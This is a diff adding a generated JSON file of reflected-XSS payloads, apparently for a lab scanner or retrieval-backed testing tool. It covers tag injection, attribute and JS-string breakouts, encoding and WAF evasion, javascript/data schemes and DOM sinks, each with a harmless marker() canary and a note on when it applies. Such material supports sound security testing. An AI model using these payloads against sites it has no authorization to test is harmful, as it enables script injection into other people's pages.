@@ -1,0 +1,213 @@
+{
+  "doc_format": 1,
+  "note": "generated - edit payloads.src.json and rerun python -m rag.gen_payloads",
+  "payloads": {
+    "xss-01-html-body-tag-injection": [
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker() executes despite the blacklist",
+        "source": "PayloadsAllTheThings XSS (MIT), case-variant family",
+        "value": "<ScRiPt>marker()</ScRiPt>",
+        "when": "naive lowercase-only 'script' blacklist observed in a failed probe"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker() fires on the broken-image error event",
+        "source": "PayloadsAllTheThings XSS (MIT), adapted to marker canary",
+        "value": "<img src=x onerror=marker()>",
+        "when": "raw-HTML reflection where the 'script' tag name is blacklisted"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker() executes in the headless browser (observable DOM marker set)",
+        "source": "HackTricks XSS chunk example, lab-canary form",
+        "value": "<script>marker()</script>",
+        "when": "marker value lands in HTML text and angle brackets survive reflection unescaped"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker() fires on element load",
+        "source": "PayloadsAllTheThings XSS (MIT), adapted to marker canary",
+        "value": "<svg onload=marker()>",
+        "when": "raw-HTML reflection where onerror/img are filtered but svg is not"
+      }
+    ],
+    "xss-02-attribute-context-event-handlers": [
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker() fires automatically on focus after page load",
+        "source": "HackTricks XSS chunk example",
+        "value": "\" autofocus onfocus=\"marker()",
+        "when": "reflection lands inside a double-quoted attribute of an input element; quotes not encoded"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker() fires on the element error event",
+        "source": "PayloadsAllTheThings XSS (MIT), adapted",
+        "value": "\" onerror=\"marker() x=\"",
+        "when": "attribute reflection on media-like elements with a failing resource"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker() executes when the verifier hovers the element",
+        "source": "PayloadsAllTheThings XSS (MIT), adapted",
+        "value": "\" onmouseover=\"marker()",
+        "when": "attribute reflection on a visible element; verifier can drive a hover"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "host tag closes and marker() fires in the new element",
+        "source": "PayloadsAllTheThings XSS (MIT), close-tag family",
+        "value": "\"><svg onload=marker()>",
+        "when": "attribute reflection where the quote is encoded but '<' survives"
+      }
+    ],
+    "xss-03-js-string-context-breakout": [
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker() executes; trailing quote commented out",
+        "source": "PayloadsAllTheThings XSS (MIT), quote-breakout family",
+        "value": "\";marker();//",
+        "when": "reflection inside a double-quoted inline-script string literal"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "native interpolation runs marker()",
+        "source": "HackTricks XSS chunk example",
+        "value": "${marker()}",
+        "when": "reflection inside a backtick template literal"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker() executes; trailing quote commented out",
+        "source": "HackTricks XSS chunk example",
+        "value": "';marker();//",
+        "when": "reflection inside a single-quoted inline-script string literal"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "HTML parser ends the script block; marker() fires in the new element",
+        "source": "PayloadsAllTheThings XSS (MIT), script-close family",
+        "value": "</script><svg onload=marker()>",
+        "when": "quotes are backslash-escaped but the script element itself is not protected"
+      }
+    ],
+    "xss-04-encoding-and-waf-evasion": [
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "double decoding yields live markup; marker() executes",
+        "source": "PayloadsAllTheThings XSS (MIT), double-encoding family",
+        "value": "%253Csvg onload=marker()%253E",
+        "when": "the value is URL-decoded twice (framework + handler)"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "decoded markup reaches the page; marker() executes",
+        "source": "PayloadsAllTheThings XSS (MIT), URL-encoding family",
+        "value": "%3Csvg onload=marker()%3E",
+        "when": "the parameter is URL-decoded before reflection"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "entities decode at the sink; marker() executes",
+        "source": "HackTricks XSS chunk example, entity layer",
+        "value": "&lt;svg onload=marker()&gt;",
+        "when": "the value is entity-decoded once before insertion into markup"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "slash separates attributes; marker() executes",
+        "source": "PayloadsAllTheThings XSS (MIT), separator family",
+        "value": "<svg/onload=marker()>",
+        "when": "space characters inside the tag are filtered but '/' is not"
+      }
+    ],
+    "xss-05-scheme-based-javascript-data": [
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "mixed-case scheme bypasses the check; marker() executes",
+        "source": "PayloadsAllTheThings XSS (MIT), case-variant family",
+        "value": "JaVaScRiPt:marker()",
+        "when": "the scheme is matched case-sensitively by the filter"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "rendered document executes marker() on load",
+        "source": "PayloadsAllTheThings XSS (MIT), data-scheme family",
+        "value": "data:text/html,<svg onload=marker()>",
+        "when": "value feeds a document-rendering attribute in an embedding context"
+      },
+      {
+        "encoding": "raw tab inside the scheme",
+        "lab_safe": true,
+        "signal": "whitespace-normalized scheme still executes marker()",
+        "source": "PayloadsAllTheThings XSS (MIT), whitespace family",
+        "value": "java\tscript:marker()",
+        "when": "the scheme check strips or ignores embedded whitespace"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "marker() executes on link activation (verifier clicks)",
+        "source": "HackTricks XSS chunk example",
+        "value": "javascript:marker()",
+        "when": "the parameter value becomes the href of a link the verifier can activate"
+      }
+    ],
+    "xss-06-dom-sources-and-sinks": [
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "interpolation runs marker()",
+        "source": "hand-written lab fixture",
+        "value": "#${marker()}",
+        "when": "sourced fragment flows into a template literal before evaluation"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "DOM marker appears after load with the fragment set",
+        "source": "HackTricks DOM XSS chunk example",
+        "value": "#<svg onload=marker()>",
+        "when": "client script reads location.hash into an innerHTML/document.write sink"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "DOM marker appears after load with the query set",
+        "source": "HackTricks DOM XSS chunk example",
+        "value": "?q=<svg onload=marker()>",
+        "when": "client script reads location.search into a markup sink"
+      },
+      {
+        "encoding": "none",
+        "lab_safe": true,
+        "signal": "expression evaluates; DOM marker set",
+        "source": "HackTricks DOM XSS chunk, script-sink family",
+        "value": "marker()",
+        "when": "the sourced value reaches an eval-like or string-timer sink (no markup needed)"
+      }
+    ]
+  },
+  "source_hash": "9849b3d5a9e23bbc03554cda2cadfe931539f12db58c20b6ab126a1dcc7893c2",
+  "version": "3d3164c7f8ba",
+  "vuln_class": "xss_reflected"
+}
